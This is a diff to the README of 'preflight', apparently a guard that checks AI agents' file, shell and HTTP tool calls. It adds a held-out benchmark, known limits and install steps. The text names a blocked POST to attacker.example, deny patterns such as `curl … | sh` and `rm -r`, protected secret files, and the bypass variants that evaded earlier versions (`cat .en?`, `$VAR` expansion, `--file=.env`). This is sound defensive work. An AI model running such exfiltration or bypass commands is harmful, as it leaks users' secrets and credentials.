@@ -18,18 +18,31 @@ BLOCKED http {"url": "https://attacker.example/collect", "method": "POST", ...}
 ## What it checks
 | Tool | Rules |
 |---|---|
-| `read_file` / `write_file` | the path must resolve inside the workspace (traversal and symlinks resolved); deny globs (`.env`, `.ssh`, keys, `.git`); separate read and write scopes; size cap |
-| `shell` | every segment of a pipe or chain must be allow-listed; deny patterns (`rm -r`, `curl … \| sh`, `sudo`, `chmod 777`, …); no command substitution; path arguments are checked too |
+| `read_file` / `write_file` | the path must resolve inside the workspace (traversal and symlinks resolved); deny globs (`.env`, `.env.*`, `.ssh`, keys, `.git`), matched case-insensitively; separate read and write scopes; size cap |
+| `shell` | every segment of a pipe, chain or background job must be allow-listed; deny patterns (`rm -r`, `curl … \| sh`, `sudo`, `chmod 777`, `python3 -c`, …); no command substitution or `$VAR` expansion; every argument is checked as a path after brace and glob expansion (`cat .en?` is a deny), including `--opt=path`, `rev:path` and redirect targets (writes must be in write scope); `grep -r` is denied over a tree that holds a denied file |
 | `http` | https only; SSRF guard (private, loopback, link-local and cloud-metadata addresses); host allow list; writes off by default |
 | any call | secret egress: API keys, tokens and private keys in any argument are a deny |
 | unknown tool | deny |
 
 ## Benchmark
-`python3 bench/run.py` replays 42 labeled tool calls (30 attacks across 16 classes, 12 benign):
+`python3 bench/run.py` replays labeled tool calls against a throwaway workspace that holds real `.env`, key and `.ssh` files (`bench/fixture.py`).
 
-`attacks blocked 30/30 · benign wrongly blocked 0/12 · ~25 µs per check`
+| Set | Cases | Attacks blocked | Benign wrongly blocked | Time |
+|---|---|---|---|---|
+| development (`bench/cases.json`) | 42 | 30/30 | 0/12 | ~30 µs per check |
+| held-out (`bench/heldout.json`, `python3 bench/run.py heldout`) | 47 | 32/32 | 0/15 | ~50 µs per check |
 
-The first run missed one case (`cat .env`: a relative path inside a shell command). That gap is fixed, and the case is now a test. These 42 calls are a development set; a held-out set is next.
+The development set is what the code was first built against. The held-out set (32 attack variants, 15 benign calls) was written before the fixes below. Its first run blocked **13/32** attacks and wrongly blocked **2/15** benign calls. The misses were shell globs (`cat .en?`, `cat *.env`), upper-case names (`.ENV`), `$VAR` expansion, redirect writes, `--file=.env`, `grep -r`, `.env.local`, `python3 -c`, two secret formats, and `git log` being blocked. Those are fixed and every case is now a test, so the held-out set has been used for tuning too; a fresh set is the honest next test.
+
+## Limits
+- An allow-listed interpreter (`python3`, `pytest`) runs whatever script the workspace holds. Preflight checks the call, not what the script does, so keep `write_globs` away from code you run.
+- It is conservative: a glob that could match a protected name is denied even when quoted (`grep '.*' x`), `$` outside single quotes is denied, and `.env.example` is covered by `.env.*`.
+- `git config` stays off the allow list: it can set a pager or alias that runs any command. Read-only `git log` / `git show` are allowed.
+
+## Install
+```
+pip install git+https://github.com/bradyuan/preflight   # package: preflight-guard, no dependencies, Python 3.10+
+```
 
 ## Use
 ```python
